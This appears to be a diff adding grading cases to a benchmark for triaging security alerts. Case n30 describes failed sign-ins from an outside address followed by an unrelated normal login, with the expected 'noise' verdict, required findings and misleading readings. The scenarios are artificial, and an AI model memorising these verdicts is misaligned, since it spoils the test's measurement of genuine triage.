+misleading = ["noise because kofi is administrator on build-01", "a system account of a package: no package was installed, and the user id is that of a person"]
+
+[[case]]
+id = "n30"
+kind = "failed-then-success"
+machine = "web-01"
+begins = 2026-12-22T16:51:00Z
+verdict = "noise"
+reason = "The sign-in of tomas and the failures have nothing to do with each other: the failures came from a stranger on the internet with names that do not exist."
+start = "login"
+start_rule = "5715"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "test", from = "198.51.100.140", count = 6, every = 1, exists = false, label = "tries" },
+  { at = 7, do = "failed-sign-ins", account = "ftpuser", from = "198.51.100.140", count = 6, every = 1, exists = false, label = "tries" },
+  { at = 31, do = "sign-in", account = "tomas", from = "10.20.30.51", lasts = 260, label = "login" },
+]
+must_find = [
+  { fact = "tomas came from the usual workstation at a usual hour", labels = ["login"] },
+  { fact = "the failures came from another address and were for other names", labels = ["tries"] },
+  { fact = "web-01 is open to the internet, and the asset list expects such attempts", labels = ["tries"] },
+]
+nothing_found = ["no failed logins for tomas", "no sign-in from 198.51.100.140"]
+misleading = ["real because a sign-in follows many failures within seconds"]
